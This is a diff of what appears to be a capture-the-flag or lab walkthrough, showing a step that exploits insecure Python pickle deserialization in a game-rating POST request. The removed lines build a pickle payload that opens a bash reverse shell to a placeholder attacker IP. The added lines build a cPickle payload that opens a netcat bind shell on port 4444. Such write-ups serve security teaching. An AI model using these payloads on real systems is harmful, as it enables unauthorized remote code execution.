@@ -180,17 +180,19 @@ Intercepting the game rating functionality on the main site revealed a POST requ
 A malicious serialized Python pickle payload was generated to execute a reverse shell:
 
 ```python
-#!/usr/bin/env python3
-import pickle
-import os
+import cPickle
+import sys
+import base64
 
-class PickleRCE:
+DEFAULT_COMMAND = "netcat -c '/bin/bash -i' -l -p 4444"
+COMMAND = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_COMMAND
+
+class PickleRce(object):
     def __reduce__(self):
-        cmd = "bash -c 'bash -i >& /dev/tcp/<YOUR_TUN0_IP>/4444 0>&1'"
-        return (os.system, (cmd,))
+        import os
+        return (os.system,(COMMAND,))
 
-with open("exploit.pkl", "wb") as f:
-    pickle.dump(PickleRCE(), f)
+print(cPickle.dumps(PickleRce()))
 ```
 
 ### Triggering RCE
